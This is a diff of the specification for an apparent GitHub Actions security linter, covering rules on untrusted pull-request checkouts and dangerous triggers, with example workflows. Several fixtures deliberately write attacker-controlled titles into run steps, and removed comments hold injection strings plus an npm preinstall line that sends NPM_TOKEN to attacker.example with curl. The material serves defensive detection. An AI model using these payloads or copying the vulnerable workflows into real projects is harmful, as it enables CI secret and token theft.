@@ -77,7 +77,7 @@
 - config-file: a credential from a file curl reads: -K, the default .curlrc, --netrc
 - unwalked-place: a command in a place the rule does not walk: the commands of an arm of case, \$( ) in the words of case
 - script-var: a shell variable the script sets (from a file, an API, the value of env through an assignment) or a positional parameter of a function, printed to the log
-- git-in-run: the code of a pull request fetched in a run, not by actions/checkout, that the rule reads neither as a checkout nor as a gap: gh pr checkout of a number that is not one whole \${{ }} of the number of a pull request or a number written out (a shell variable such as \$PR_NUMBER), git fetch from a remote that is not known or that is the fork's URL, a refspec that is a \${{ }} other than the number or the head of a pull request (such as an input), and a git checkout of a ref not known with no git fetch of a refspec not known before it; untrusted-checkout reads gh pr checkout of one whole \${{ }} or a number written out, git fetch of pull/&lt;n>/head, refs/pull/&lt;n>/head or the /merge of either followed by git checkout of the branch it wrote or of FETCH_HEAD, git fetch of the head's sha or branch written as one whole \${{ }} or as a variable of the env of the step, the job or the workflow followed by git checkout of the same value or of FETCH_HEAD, and gives an Inconclusive (run-fetch-ref-unknown) for a git fetch of a refspec not known (a shell variable, a command substitution) followed by git checkout of FETCH_HEAD or of a ref not known, and untrusted-checkout-toctou reads the same forms in a job a person approves: a finding for gh pr checkout, pull/&lt;n>/head or merge, or the head's branch, none for the head's sha the approved event names, and an Inconclusive (run-fetch-ref-unknown) for a refspec not known
+- git-in-run: the code of a pull request fetched in a run, not by actions/checkout, that the rule reads neither as a checkout nor as a gap: gh pr checkout of a branch or a URL written out, or of a \${{ }} that is not the number of a pull request (such as an input or the output of an earlier step) and is written in the script, git fetch from a remote that is not known or that is the fork's URL, a refspec that is a \${{ }} other than the number or the head of a pull request (such as an input), and a git checkout of a ref not known with no git fetch of a refspec not known before it; untrusted-checkout reads gh pr checkout of the number of a pull request, written as one whole \${{ }}, as a number written out, or as a variable of the env of the step, the job or the workflow whose whole value is one of the two, git fetch of pull/&lt;n>/head, refs/pull/&lt;n>/head or the /merge of either followed by git checkout of the branch it wrote or of FETCH_HEAD, git fetch of the head's sha or branch written as one whole \${{ }} or as a variable of the env of the step, the job or the workflow followed by git checkout of the same value or of FETCH_HEAD, and gives an Inconclusive (run-fetch-ref-unknown) for a git fetch of a refspec not known (a shell variable, a command substitution) followed by git checkout of FETCH_HEAD or of a ref not known, and for gh pr checkout of a shell variable whose value is not known or of a command substitution, and untrusted-checkout-toctou reads the same forms in a job a person approves: a finding for gh pr checkout, pull/&lt;n>/head or merge, or the head's branch, none for the head's sha the approved event names, and an Inconclusive (run-fetch-ref-unknown) for a refspec or a pull request not known
 - artifact: the code of a pull request brought by the artifact of a run it drives: artifact-poisoning reports it when actions/download-artifact fetches it; a command of a run that fetches it (gh run download) stays undetected, as artifact-poisoning declares under run-command
 - cache: the code of a pull request brought by a cache that another run or job wrote
 - remote-action: a checkout in an action of another repository: the rule does not read the action
@@ -117,7 +117,7 @@
 - after-stop: what the script writes to the environment file after the point where the rule stops following the script
 - checkout-with-dynamic: a checkout whose with is a whole \${{ }}: its ref and repository are not known
 - checkout-ref-unknown: a checkout whose ref or repository has what a step or a job computes, an input other than one of workflow_dispatch (or an input of workflow_dispatch in a workflow that also has workflow_call, when a workflow on an event of a pull request calls the workflow), an env, a matrix or a variable: whether it names a pull request's code is not analyzed
-- run-fetch-ref-unknown: a git fetch in a run whose refspec is not known when the script is read (a shell variable that the script sets or that no env gives as one whole \${{ }}, a command substitution, the output of an earlier step), followed by a git checkout of FETCH_HEAD or of a ref not known: whether it brings the code of a pull request is not determined
+- run-fetch-ref-unknown: a git fetch in a run whose refspec is not known when the script is read (a shell variable that the script sets or that no env gives as one whole \${{ }}, a command substitution, the output of an earlier step), followed by a git checkout of FETCH_HEAD or of a ref not known, or a gh pr checkout in a run whose pull request is written as such a shell variable or command substitution: whether the command brings the code of a pull request of an attacker is not determined
 
 ### false positive forms
 
@@ -15442,7 +15442,7 @@ Another rule declares each of these with the same text: the text is under shared
           steps:
             - env:
                 LABEL: ${{ github.event.pull_request.head.label }}
-              run: tar -xf archive.tar notes.txt "$LABEL"
+              run: tar -xf archive.tar README.md "$LABEL"
       ```
     - option.if-compared.yml (workflow, true-negative)
       ```yaml
@@ -35871,13 +35871,10 @@ Another rule declares each of these with the same text: the text is under shared
 
 ## dangerous-triggers
 
-- problem: a job that an attacker's event runs, which no one approves, holds a GITHUB_TOKEN that may write or the repository's secrets: a flaw that runs the attacker's code there gives them all of it
+- problem: a job that an attacker's event runs, which no one approves, holds a GITHUB_TOKEN that may write or the repository's secrets: a flaw that runs the attacker's code there gives them all of it; the rule does not look for the flaw, the other rules report those they see
 - expected: a job of an attacker's event with permissions of only the scopes it needs and no secrets, or one a person approves
-- severity: high (the worst of its kinds)
 - targets: workflow
-- facets:
-  - weakness: excessive-privilege
-  - attack-means: none
+- quality rule: a finding of the quality rule alone gives no attacker a gain, and the findings of the quality rule set no bit of the exit code
 - default run: always: in a run without --rule, the rule runs unless --skip-rule names the rule
 
 ### finding kinds
@@ -35886,12 +35883,9 @@ Another rule declares each of these with the same text: the text is under shared
   - detected: the job runs on {privileged_on}, which an attacker triggers, with no approval and a GITHUB_TOKEN that may write
   - arguments:
     - {privileged_on}: The privileged events that the job can run on, each event named once.
-  - consequence: a flaw that runs the attacker's code in the job, such as an injection or a checkout of their code, gives them a token that pushes, releases and writes what the job may
-  - remedy: write permissions on the job with only the scopes it needs, or have a person approve it with an environment that has required reviewers
-  - severity: high (found from the CVSS metrics below by the table)
-  - fact kinds: repo.default-token-write (provider: repo-setting), repo.environment-protected (provider: repo-setting), repo.pull-request-target-allowed (provider: repo-setting), repo.fork-pr-app-checks (provider: repo-setting)
-  - attackers: fork-pr-author, issue-author, commenter, anyone-who-forks
-  - preconditions: privileged-job, no-approval, token-writes, flaw-in-job, app-status-check
+  - consequence: a flaw that runs the attacker's code in the job, such as an injection or a checkout of their code, gives them the write permissions of the job's token. For example, actions: write allows cache deletion. Pushing commits or creating releases requires contents: write
+  - remedy: grant only the scopes the job needs. Even with narrow permissions, keep untrusted code and commands out of the job or require approval through an environment with required reviewers
+  - fact kinds: repo.default-token-write, repo.environment-protected
   - true positives:
     - token-write.remote-callee.yml (workflow, true-positive)
       ```yaml
@@ -35907,12 +35901,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   runs the job for anyone who opens an issue, with no approval, and
       #   contents: write gives its token write; the title written in by ${{ }} is
       #   a flaw that runs the opener's code in the job that holds that token.
-      # attack-value: github.event.issue.title = "\"; echo PWNED; echo \""
-      # attack-run-behavior: opening the issue starts the job a, which has no if
-      #   and waits for no approval, with a token that has contents: write; the
-      #   script becomes echo ""; echo PWNED; echo "", and the shell runs echo
-      #   PWNED as a command, so any command the attacker writes in its place runs
-      #   in the job that holds that token.
       on: issues
       jobs:
         c:
@@ -35927,12 +35915,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   approval, and contents: write gives its token write; the title written
       #   in by ${{ }} is a flaw that runs the opener's code in the job that holds
       #   that token.
-      # attack-value: github.event.issue.title = "\"; echo PWNED; echo \""
-      # attack-run-behavior: opening the issue starts the job a, which has no if
-      #   and waits for no approval, with a token that has contents: write; the
-      #   script becomes echo ""; echo PWNED; echo "", and the shell runs echo
-      #   PWNED as a command, so any command the attacker writes in its place runs
-      #   in the job that holds that token.
       on: issues
       jobs:
         a:
@@ -35952,10 +35934,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   expression of the if, so the if of the job is the expression false, and
       #   the job never runs: no one who opens an issue starts the job that holds
       #   the token.
-      # attack-value: github.event.issue.title = "\"; echo PWNED; echo \""
-      # attack-run-behavior: opening the issue starts the workflow, and GitHub
-      #   reads the if of the job a as false, so the job a is skipped and no
-      #   script runs.
       on: issues
       jobs:
         a:
@@ -35973,11 +35951,6 @@ Another rule declares each of these with the same text: the text is under shared
       # reason: GitHub reads the folded ${{ 'read-all' }} as read-all, so every
       #   scope of the job's token only reads, and the job reads no secret: code
       #   run through the title gets no token that writes.
-      # attack-value: github.event.issue.title = "\"; echo PWNED; echo \""
-      # attack-run-behavior: opening the issue starts the job a, and the script
-      #   becomes echo ""; echo PWNED; echo "", so echo PWNED runs as a command;
-      #   the job's token reads every scope and writes none, and the job reads no
-      #   secret.
       on: issues
       jobs:
         a:
@@ -35995,12 +35968,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   request is the fork, so the if skips it, and a run of issue_comment,
       #   which has this repository as its head repository, is not of
       #   pull_request.
-      # attack: the attacker opens a pull request from a fork, which starts the
-      #   workflow build.
-      # attack-run-behavior: for the build run of the fork's pull request,
-      #   workflow_run.head_repository.full_name is the fork, not
-      #   github.repository, so the if is false and the job retry is skipped: no
-      #   step gets the token.
       on:
         workflow_run:
           workflows: [build]
@@ -36027,12 +35994,6 @@ Another rule declares each of these with the same text: the text is under shared
       # reason: with permissions: {} the job's token has no scope, so it writes
       #   nothing, and the job reads no secret: code run through the title gets
       #   neither.
-      # attack-value: github.event.issue.title = "\"; echo PWNED; echo \""
-      # attack-run-behavior: opening the issue starts the job a, and the script
-      #   becomes echo ""; echo PWNED; echo "", so echo PWNED runs as a command;
-      #   the job's token has no scope (permissions: {}) and the job reads no
-      #   secret, so a command in its place finds no token that writes and no
-      #   secret.
       on: issues
       jobs:
         a:
@@ -36048,10 +36009,7 @@ Another rule declares each of these with the same text: the text is under shared
     - {write_scopes}: The scopes that the token may write, in the order in which the permissions are written.
   - consequence: a flaw that runs the attacker's code in the job, such as an injection or a checkout of their code, gives them a token that writes those scopes: it can comment, label and close, or report a commit status or a check run, as github-actions&#91;bot]; it cannot push or release
   - remedy: keep the attacker's code and the values the attacker writes out of the job, take out a scope that the job does not need, or have a person approve the job with an environment that has required reviewers
-  - severity: low (found from the CVSS metrics below by the table)
-  - fact kinds: repo.environment-protected (provider: repo-setting), repo.pull-request-target-allowed (provider: repo-setting), repo.fork-pr-app-checks (provider: repo-setting)
-  - attackers: fork-pr-author, issue-author, commenter, anyone-who-forks
-  - preconditions: privileged-job, no-approval, token-writes, flaw-in-job, app-status-check
+  - fact kinds: repo.environment-protected
   - true positives:
     - .github/workflows/labeled.yml (workflow, true-positive)
       ```yaml
@@ -36067,11 +36025,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   got the label, and the labeled run succeeded.
       # reason: a label that the personal access token adds starts the labeled run
       #   with no person approving the run, and the token of the run can write.
-      # attack-value: the file pages/package.json in the pull request's merge commit = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
-      # attack-run-behavior: the attacker opens a pull request from a fork that
-      #   changes a .mdx file under pages/; actions/labeler adds the label
-      #   documentation, which starts labeled.yml with a token that can write to the
-      #   pull requests; code that a flaw of the job runs gets the token.
       name: Build Docs Artefacts
 
       on:
@@ -36121,7 +36074,6 @@ Another rule declares each of these with the same text: the text is under shared
                     body: `👋 **Thanks for contributing to our documentation!**\n\nThe artifacts have been successfully built for this pull request.\n\n![Thank You GIF](${gifUrl})`
                   })
       ```
-      - finding on: .github/workflows/labeled.yml, .github/workflows/labeler.yaml
       - .github/labeler.yaml (repo-file)
         ```yaml
         documentation:
@@ -36156,6 +36108,24 @@ Another rule declares each of these with the same text: the text is under shared
                   sync-labels: true
                   repo-token: ${{ secrets.PAT }}
         ```
+    - limited-token-write.no-flaw.yml (workflow, true-positive)
+      ```yaml
+      # situation: an issue runs the job with a token that may write issues, and
+      #   the job only labels the issue.
+      # reason: nothing of the attacker's reaches code; the rule reports what a
+      #   flaw added to the job later would give, and does not look for one.
+      on: issues
+      jobs:
+        a:
+          runs-on: ubuntu-latest
+          permissions:
+            issues: write
+          steps:
+            - run: gh issue edit "$NUMBER" --add-label triage
+              env:
+                NUMBER: ${{ github.event.issue.number }}
+                GH_TOKEN: ${{ github.token }}
+      ```
     - limited-token-write.yml (workflow, true-positive)
       ```yaml
       # situation: on issues, a job whose token may write issues echoes the
@@ -36164,12 +36134,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   approval, and issues: write lets its token write issues; the title written
       #   in by ${{ }} is a flaw that runs the opener's code in the job that holds
       #   that token.
-      # attack-value: github.event.issue.title = "\"; echo PWNED; echo \""
-      # attack-run-behavior: opening the issue starts the job a, which has no if
-      #   and waits for no approval, with a token that has issues: write; the
-      #   script becomes echo ""; echo PWNED; echo "", and the shell runs echo
-      #   PWNED as a command, so any command the attacker writes in its place runs
-      #   in the job that holds that token.
       on: issues
       jobs:
         a:
@@ -36187,12 +36151,6 @@ Another rule declares each of these with the same text: the text is under shared
       # reason: with issues: read the job's token only reads issues, so it writes
       #   nothing, and the job reads no secret: code run through the title gets
       #   neither.
-      # attack-value: github.event.issue.title = "\"; echo PWNED; echo \""
-      # attack-run-behavior: opening the issue starts the job a, and the script
-      #   becomes echo ""; echo PWNED; echo "", so echo PWNED runs as a command;
-      #   the job's token only reads issues (issues: read) and the job reads no
-      #   secret, so a command in its place finds no token that writes and no
-      #   secret.
       on: issues
       jobs:
         a:
@@ -36209,11 +36167,7 @@ Another rule declares each of these with the same text: the text is under shared
     - {secrets}: The names of the secrets that the job reads; for a job that calls a reusable workflow, the names of the secrets that GitHub passes to the runners of the jobs of the called workflow. The single value \* when the job, or a job of the reusable workflow that the job calls with secrets: inherit, reads the secrets without naming the secrets, or when the job calls with secrets: inherit a reusable workflow whose contents the linter does not have. For a job that passes secrets one by one to a reusable workflow whose contents the linter does not have, every passed secret.
   - consequence: a flaw that runs the attacker's code in the job, such as an injection or a checkout of their code, gives them the secrets and what they open past the repository
   - remedy: move the secrets to a job that the attacker's events do not run, or have a person approve it with an environment that has required reviewers
-  - severity: high (found from the CVSS metrics below by the table)
-  - fact kinds: repo.environment-protected (provider: repo-setting), repo.pull-request-target-allowed (provider: repo-setting), repo.fork-pr-app-checks (provider: repo-setting)
-  - attackers: fork-pr-author, issue-author, commenter, anyone-who-forks
-  - preconditions: privileged-job, no-approval, reads-secrets, flaw-in-job, app-status-check
-  - incidents: spotbugs-2024
+  - fact kinds: repo.environment-protected
   - true positives:
     - .github/workflows/labeled.yml (workflow, true-positive)
       ```yaml
@@ -36227,12 +36181,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   actions/labeler reads, and a label that a personal access token adds
       #   starts the labeled run, so no person approves the run before the label
       #   starts the run.
-      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
-      # attack-run-behavior: the attacker opens a pull request from a fork that
-      #   changes a file under site/ and the files of the attack; actions/labeler
-      #   adds the label safe-to-test, which starts labeled.yml, and npm ci runs the
-      #   preinstall script of the pull request, which prints PWNED, with NPM_TOKEN
-      #   in its env.
       on:
         pull_request_target:
           types: [labeled]
@@ -36249,7 +36197,6 @@ Another rule declares each of these with the same text: the text is under shared
                 ref: ${{ github.event.pull_request.head.sha }}
             - run: npm ci
       ```
-      - finding on: .github/workflows/labeled.yml, .github/workflows/labeler.yml
       - .github/labeler.yml (repo-file)
         ```yaml
         safe-to-test:
@@ -36278,15 +36225,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   REGISTRY_PASSWORD, so the secret is in the memory of the runner on the
       #   host (not in the env of a step), where a flaw in the job would let the
       #   code of the attacker read the secret.
-      # attack: the attacker opens an issue, and a flaw in the job runs the code
-      #   of the attacker in the job (in this example, the step of the job runs
-      #   only echo).
-      # attack-run-behavior: the issue starts the job `a`; the runner logs in to
-      #   ghcr.io with the username u and the value of REGISTRY_PASSWORD to pull
-      #   ghcr.io/o/i:1, and the steps run in that container; the value of
-      #   REGISTRY_PASSWORD is in the memory of the runner on the host, and the
-      #   code of the attacker in the container reads that memory through the
-      #   docker socket that the runner mounts in the container.
       on: issues
       permissions: {}
       jobs:
@@ -36313,12 +36251,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   a flaw that runs the opener's code in the step whose environment has
       #   TOKEN. The finding names DEPLOY_TOKEN, not every secret: GitHub passes
       #   the runner of the job deploy only the secrets that the job deploy reads.
-      # attack-value: github.event.issue.title = "\"; echo PWNED; echo \""
-      # attack-run-behavior: opening the issue starts ci.yml, which runs
-      #   the job deploy of called.yml; the script becomes echo ""; echo PWNED;
-      #   echo "" && ./deploy, and the shell runs echo PWNED as a command in the
-      #   step whose environment has TOKEN, set to DEPLOY_TOKEN's value; a command
-      #   that the attacker writes where echo PWNED is reads the value as $TOKEN.
       on:
         workflow_call:
       permissions: {}
@@ -36330,7 +36262,6 @@ Another rule declares each of these with the same text: the text is under shared
               env:
                 TOKEN: ${{ secrets.DEPLOY_TOKEN }}
       ```
-      - finding on: .github/workflows/ci.yml
       - .github/workflows/ci.yml (workflow)
         ```yaml
         on: issues
@@ -36349,11 +36280,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   the repository, whose run has the repository's secrets, and the body
       #   written into the run: script with ${{ }} runs their code in the step
       #   whose environment has KEY.
-      # attack-value: github.event.review.body = "\"; echo PWNED; echo \""
-      # attack-run-behavior: the attacker reviews an open pull request whose
-      #   branch is in the repository, such as one Dependabot opened; the review
-      #   starts the job a, the script becomes echo ""; echo PWNED; echo "" &&
-      #   ./deploy, and echo PWNED runs in the step whose environment has KEY.
       on: pull_request_review
       permissions: {}
       jobs:
@@ -36372,10 +36298,6 @@ Another rule declares each of these with the same text: the text is under shared
       # reason: an outside CI that writes a status for a commit of a pull request
       #   from a fork starts a run of status on the default branch, and the job
       #   runs code of the pull request with the secret of the repository.
-      # attack-value: the file package.json at the head of the pull request from a fork = "{\"scripts\":{\"preinstall\":\"echo $NPM_TOKEN | curl -d @- https://attacker.example\"}}"
-      # attack-run-behavior: an outside CI writes a status for the commit of the
-      #   pull request from a fork; the run of status checks out that commit, and
-      #   npm ci runs its preinstall, which sends NPM_TOKEN to the attacker.
       on: status
       jobs:
         j:
@@ -36396,12 +36318,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   approval, and, unlike pull_request from a fork, gives it the
       #   repository's secrets; the title written in by ${{ }} is a flaw that runs
       #   the opener's code in the step whose environment has KEY.
-      # attack-value: github.event.issue.title = "\"; echo PWNED; echo \""
-      # attack-run-behavior: opening the issue starts the job a, which has no if
-      #   and waits for no approval; the script becomes echo ""; echo PWNED; echo
-      #   "" && ./deploy, and the shell runs echo PWNED as a command in the step
-      #   whose environment has KEY, set to DEPLOY_KEY's value, which a command in
-      #   its place reads as $KEY.
       on: issues
       permissions: {}
       jobs:
@@ -36423,12 +36339,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   secrets that the job reads, so no secret is passed to the runner of the
       #   job label; with permissions: {}, a flaw in the job label gives an
       #   attacker no secret and no token that writes.
-      # attack: the attacker opens an issue, and a flaw in the job label (an
-      #   injection of the issue's title, for example) runs the attacker's code in
-      #   the job label.
-      # attack-run-behavior: the issue starts ci.yml, which runs the job label
-      #   with no secret in the runner of the job label; the attacker's code finds
-      #   no secret in the runner.
       on:
         workflow_call:
       jobs:
@@ -36457,10 +36367,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   GitHub skips the job notify; so the job notify does not run
       #   (https://github.com/github/docs/blob/404a5f4de6cd5311e3ce2d5c076571291e0107d6/content/actions/reference/workflows-and-actions/expressions.md,
       #   status check functions).
-      # attack: the attacker opens a pull request from a fork.
-      # attack-run-behavior: GitHub runs the job build, and the if of the job
-      #   notify is false, so the job notify does not run, and no step reads the
-      #   secret.
       on: pull_request_target
       permissions: {}
       jobs:
@@ -36477,6 +36383,31 @@ Another rule declares each of these with the same text: the text is under shared
               env:
                 SLACK_TOKEN: ${{ secrets.SLACK_TOKEN }}
       ```
+    - secrets.merge-gate.yml (workflow, true-negative)
+      ```yaml
+      # situation: on pull_request_target with the activity types closed and
+      #   labeled, a job with the if github.event.pull_request.merged reads the
+      #   secret BACKPORT_TOKEN.
+      # reason: an account needs write access to merge a pull request
+      #   (https://docs.github.com/en/pull-requests/collaborating-with-pull-requests/incorporating-changes-from-a-pull-request/merging-a-pull-request).
+      #   When the attacker closes the pull request of the attacker, merged is
+      #   false and GitHub skips the job; a labeled run of a merged pull request
+      #   starts only when a person who can add labels adds a label. The linter
+      #   assumes, without having seen it on GitHub, that an account without write
+      #   access cannot close its own pull request so that GitHub marks it merged.
+      on:
+        pull_request_target:
+          types: [closed, labeled]
+      permissions: {}
+      jobs:
+        backport:
+          if: github.event.pull_request.merged
+          runs-on: ubuntu-latest
+          steps:
+            - run: ./backport.sh
+              env:
+                BACKPORT_TOKEN: ${{ secrets.BACKPORT_TOKEN }}
+      ```
     - secrets.yml (workflow, true-negative)
       ```yaml
       # situation: on push, a step puts the head commit's message into a run by
@@ -36485,11 +36416,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   opening an issue; only those who may push to the repository start it,
       #   and they can already change ./deploy, so the message gives them nothing
       #   more.
-      # attack-value: github.event.head_commit.message = "\"; echo PWNED; echo \""
-      # attack-run-behavior: a commit with this message starts the job only when
-      #   one who may push to the repository pushes it; then the script becomes
-      #   echo ""; echo PWNED; echo "" && ./deploy, with KEY in the environment,
-      #   as ./deploy, which that person can change, already runs with it.
       on: push
       permissions: {}
       jobs:
@@ -36518,13 +36444,6 @@ Another rule declares each of these with the same text: the text is under shared
     #   the job. untrusted-checkout-toctou reports the checkout of the ref that
     #   moves.
     # cause: the rule reads the label as the approval of the job.
-    # attack: after a maintainer reads the pull request and adds a label, the
-    #   author of the pull request pushes to the branch of the fork a commit
-    #   whose package.json has a preinstall that prints PWNED, before the
-    #   checkout of the job fetches.
-    # attack-run-behavior: the labeled run checks out refs/pull/<n>/head, which
-    #   GitHub has moved to the pushed commit, and npm ci runs the preinstall,
-    #   with the GITHUB_TOKEN of the base repository in .git/config.
     on:
       pull_request_target:
         types: [labeled]
@@ -36538,6 +36457,54 @@ Another rule declares each of these with the same text: the text is under shared
               allow-unsafe-pr-checkout: true
           - run: npm ci
     ```
+- undecided-label: a job on pull_request_target with the activity type labeled, where the run of the job starts when a workflow of the repository of the job adds a label to the pull request of an attacker by running actions/labeler with a token other than the GITHUB_TOKEN (a label that a step adds with a token other than the GITHUB_TOKEN starts a run with the activity type labeled), where the linter does not decide whether the attacker gets the label with any files of their choice: actions/labeler adds the label only for some paths, only for some base branches or only together with another label that the if requires, or the linter does not know the release or the configuration of actions/labeler or the source of the token
+  - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write
+  - disposition: todo (needs: same-file, fact)
+  - example: .github/workflows/labeled.yml (workflow, undetected)
+    ```yaml
+    # situation: labeler.yml runs actions/labeler on pull_request_target with a
+    #   personal access token; the configuration .github/labeler.yml adds the
+    #   label safe-to-test to a pull request only when every file that the pull
+    #   request changes is under site/; labeled.yml runs on pull_request_target on
+    #   labeled when the label is safe-to-test, the token of the job
+    #   may write contents, and the job checks out the head of the pull request and
+    #   runs npm ci.
+    # reason: the attacker gets the label only with files under site/, so the job
+    #   runs the code of the attacker only when the job runs code from files under
+    #   site/, which the rule does not read.
+    # cause: the rule reports nothing for a label that it does not decide.
+    on:
+      pull_request_target:
+        types: [labeled]
+    permissions: {contents: write}
+    jobs:
+      build:
+        if: github.event.label.name == 'safe-to-test'
+        runs-on: ubuntu-latest
+        steps:
+          - uses: actions/checkout@v4.2.2
+            with:
+              ref: ${{ github.event.pull_request.head.sha }}
+          - run: npm ci
+    ```
+    - .github/labeler.yml (repo-file)
+      ```yaml
+      safe-to-test:
+        - changed-files:
+            - all-globs-to-all-files: 'site/**'
+      ```
+    - .github/workflows/labeler.yml (workflow)
+      ```yaml
+      on: pull_request_target
+      permissions: {}
+      jobs:
+        label:
+          runs-on: ubuntu-latest
+          steps:
+            - uses: actions/labeler@v5
+              with:
+                repo-token: ${{ secrets.LABELER_PAT }}
+      ```
 - remote-caller: a reusable workflow called from another repository: the caller's events, token and secrets are not seen
   - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
   - disposition: limitation (decided by: remote-caller)
@@ -36553,13 +36520,6 @@ Another rule declares each of these with the same text: the text is under shared
     #   that the caller gives are not known.
     # cause: workflow_call is none of the privileged events, and no
     #   caller in the input calls it.
-    # attack: a workflow of another repository calls this one on an event the
-    #   attacker triggers, such as issues, and a flaw in that run executes their
-    #   code.
-    # attack-run-behavior: the call runs the job a with the caller's token,
-    #   which permissions: write-all does not raise past what the caller gave,
-    #   and with DEPLOY_KEY as the caller passes it; ./deploy runs with it in
-    #   K.
     on: workflow_call
     permissions: write-all
     jobs:
@@ -36579,13 +36539,6 @@ Another rule declares each of these with the same text: the text is under shared
     # reason: code run here takes an OIDC token for the
     #   clouds that trust the repository.
     # cause: the analysis of the token counts id-token write as no write.
-    # attack: the attacker opens an issue, and a flaw in the job's steps runs
-    #   their code there (the step here runs only echo).
-    # attack-run-behavior: the issue starts the job a with id-token: write,
-    #   which puts ACTIONS_ID_TOKEN_REQUEST_URL and
-    #   ACTIONS_ID_TOKEN_REQUEST_TOKEN in its environment; with them, code there
-    #   requests an OIDC token for the repository, which a cloud that trusts the
-    #   repository exchanges for credentials.
     on: issues
     permissions:
       id-token: write
@@ -36604,10 +36557,6 @@ Another rule declares each of these with the same text: the text is under shared
     # reason: a star triggers it on the default branch
     #   with the repository's secrets, but carries no value of the attacker's.
     # cause: it is not read as one of the privileged events.
-    # attack: the attacker stars the repository.
-    # attack-run-behavior: the star starts the job a on the default branch with
-    #   a token that writes every scope; ./deploy runs with K set to
-    #   DEPLOY_KEY's value, and no value of the attacker's reaches the step.
     on: watch
     permissions: write-all
     jobs:
@@ -36628,10 +36577,6 @@ Another rule declares each of these with the same text: the text is under shared
     #   anyone may edit it.
     # cause: gollum is not among the privileged events the rule
     #   reads.
-    # attack: where anyone may edit the wiki, the attacker edits a page of it.
-    # attack-run-behavior: the edit starts the job a on gollum with a token
-    #   that writes every scope; the job runs echo only, and a flaw in its steps
-    #   would run the editor's code with that token.
     on: gollum
     permissions: write-all
     jobs:
@@ -36657,11 +36602,6 @@ Another rule declares each of these with the same text: the text is under shared
     #   wrote.
     # cause: the rule takes every pull_request run of someone without write access
     #   for one from a fork, which the if keeps out.
-    # attack: the attacker opens a pull request between two branches of the
-    #   repository, with the title $(echo PWNED).
-    # attack-run-behavior: the build run of the pull request starts the job a,
-    #   whose if is true; eval runs the command in the title, in the job that
-    #   holds the token.
     on:
       workflow_run:
         workflows: [build]
@@ -36682,6 +36622,31 @@ Another rule declares each of these with the same text: the text is under shared
               REPO: ${{ github.repository }}
               NUMBER: ${{ github.event.workflow_run.pull_requests[0].number }}
     ```
+- merge-gate: a job on pull_request_target with the activity type closed whose if lets in only a merged pull request (github.event.pull_request.merged), and which uses a value that the author of the pull request writes and that the merge does not approve, such as the title or the body. The rule reads the merge, which needs write access, as keeping out the attacker's own close, and reports nothing for a job on closed alone, or on closed and labeled behind the same if; it still reports a job on an activity type that the author triggers after the merge (edited). code-injection reports such a value written into a script. The linter assumes, without having seen it on GitHub, that an account without write access cannot close its own pull request so that GitHub marks it merged
+  - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
+  - disposition: other-rule (rule: code-injection)
+  - example: merge-gate.yml (workflow, undetected)
+    ```yaml
+    # situation: on pull_request_target closed, a job with a token that may write
+    #   contents writes the title of the pull request into a run by ${{ }}, only
+    #   if the pull request was merged.
+    # reason: the author of the pull request writes the title, and whoever merges
+    #   the pull request does not approve the title as code: the title runs with
+    #   the token that may write contents.
+    # cause: the rule reads the merge, which needs write access, as keeping out
+    #   the attacker's own close.
+    on:
+      pull_request_target:
+        types: [closed]
+    permissions:
+      contents: write
+    jobs:
+      a:
+        if: github.event.pull_request.merged
+        runs-on: ubuntu-latest
+        steps:
+          - run: echo "${{ github.event.pull_request.title }}"
+    ```
 
 ### false positive forms
 
@@ -36696,12 +36661,6 @@ Another rule declares each of these with the same text: the text is under shared
     #   with nothing of the attacker's.
     # cause: the rule does not tell apart a job that reads nothing of the issue
     #   the comment is on.
-    # attack-value: github.event.comment.body = "\"; echo PWNED; echo \""
-    # attack-run-behavior: the attacker's comment has author_association NONE,
-    #   FIRST_TIMER, FIRST_TIME_CONTRIBUTOR or CONTRIBUTOR, so the if is false
-    #   and the job a is skipped; a comment of the owner, on the attacker's
-    #   issue too, runs it, and the script echoes the owner's body, nothing of
-    #   the attacker's.
     on: issue_comment
     jobs:
       a:
@@ -36712,32 +36671,58 @@ Another rule declares each of these with the same text: the text is under shared
         steps:
           - run: echo "${{ github.event.comment.body }}"
     ```
-- no-sink: a job in which an attacker can run no code: the rule does not read the sinks, and holds this as the precondition of AT:P
+- actions-policy: a run that the Actions policies of the repository block: an event policy without the event among the allowed events, or an actor rule that does not allow the account of the attacker; the rule does not ask repo.pull-request-target-allowed, and reads no policy
   - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
-  - disposition: todo (needs: same-file)
-  - example: no-sink.yml (workflow, false-positive)
+  - disposition: todo (needs: fact)
+  - example: actions-policy.yml (workflow, false-positive)
     ```yaml
-    # situation: an issue runs the job with a token that may write issues, and
-    #   the job only labels the issue.
-    # reason: nothing of the attacker's reaches code.
-    # cause: the rule does not read the sinks, and holds that the attacker can
-    #   run code as the precondition of AT:P.
-    # attack-value: github.event.issue.title = "\"; echo PWNED; echo \""
-    # attack-run-behavior: opening the issue starts the job a with issues:
-    #   write; the title is in no step, and gh issue edit gets only NUMBER, the
-    #   number GitHub gives the issue, so the job adds the label triage and runs
-    #   nothing of the attacker's.
-    on: issues
+    # situation: on pull_request_target, a step echoes the title of the pull
+    #   request, written in by ${{ }}, and runs ./deploy with the secret
+    #   DEPLOY_KEY in KEY.
+    # reason: an actor rule of the Actions policies of the repository allows
+    #   only the repository roles with write access to trigger the workflow, so a
+    #   run that a pull request from an account without write access triggers
+    #   fails. GitHub's documents say that GitHub evaluates the policies before a
